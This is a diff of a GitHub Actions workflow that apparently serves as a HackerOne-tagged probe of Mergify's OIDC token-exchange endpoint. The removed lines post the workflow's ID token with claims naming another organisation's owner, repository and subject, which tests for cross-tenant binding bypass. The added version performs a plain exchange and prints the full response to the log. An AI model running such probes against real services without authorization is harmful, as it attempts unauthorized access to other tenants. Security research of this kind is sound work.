@@ -1,4 +1,4 @@
-name: OIDC cross-org exchange binding probe
+name: OIDC exchange probe
 on: workflow_dispatch
 permissions:
   id-token: write
@@ -7,20 +7,10 @@ jobs:
   exchange:
     runs-on: ubuntu-latest
     steps:
-      - name: request JWT and test exchange binding
+      - name: request and exchange
         run: |
           J=$(curl -sS -H "Authorization: Bearer $ACTIONS_ID_TOKEN_REQUEST_TOKEN" "$ACTIONS_ID_TOKEN_REQUEST_URL&audience=https://api.mergify.com")
           IDT=$(echo "$J" | python3 -c "import sys,json;print(json.load(sys.stdin)['value'])")
-          echo "$IDT" | cut -d. -f2 | python3 -c "import sys,base64,json;s=sys.stdin.read().strip();s+='='*(-len(s)%4);print('ID_TOKEN_CLAIMS='+json.dumps(json.loads(base64.urlsafe_b64decode(s)),sort_keys=True))"
-          case_post() { NAME="$1"; BODY="$2"; RESP=$(curl -sS -w '\nSTATUS:%{http_code}' -X POST 'https://api.mergify.com/v1/ci/oidc/exchange' -H 'Content-Type: application/json' -H 'X-HackerOne: jay-shah' --data "$BODY"); CODE=$(echo "$RESP"|tail -1|cut -d: -f2); DATA=$(echo "$RESP"|sed '$d'); echo "CASE=$NAME STATUS=$CODE BODY_B64=$(printf '%s' "$DATA"|base64 -w0)"; }
-          export IDT
-          CTRL=$(python3 -c "import os,json;print(json.dumps({'id_token':os.environ['IDT']}))")
-          OR=$(python3 -c "import os,json;print(json.dumps({'id_token':os.environ['IDT'],'owner':'mhgtest-org-b','repository':'mhgtest-org-b/mhgtest-repo-b'}))")
-          RO=$(python3 -c "import os,json;print(json.dumps({'id_token':os.environ['IDT'],'repository_owner':'mhgtest-org-b','repository':'mhgtest-repo-b'}))")
-          IDS=$(python3 -c "import os,json;print(json.dumps({'id_token':os.environ['IDT'],'owner_id':364585778,'repository_id':1482732463}))")
-          SUB=$(python3 -c "import os,json;print(json.dumps({'id_token':os.environ['IDT'],'subject':'repo:mhgtest-org-b/mhgtest-repo-b:ref:refs/heads/main'}))")
-          case_post control "$CTRL"
-          case_post owner_repository "$OR"
-          case_post repository_owner "$RO"
-          case_post owner_ids "$IDS"
-          case_post subject "$SUB"
+          RESP=$(curl -sS -i -X POST "https://api.mergify.com/v1/ci/oidc/exchange" -H "Content-Type: application/json" -H "X-HackerOne: jay-shah" --data "$(python3 -c "import json,sys;print(json.dumps({'id_token':sys.argv[1]}))" "$IDT")")
+          echo "--- exchange response ---"
+          echo "$RESP"
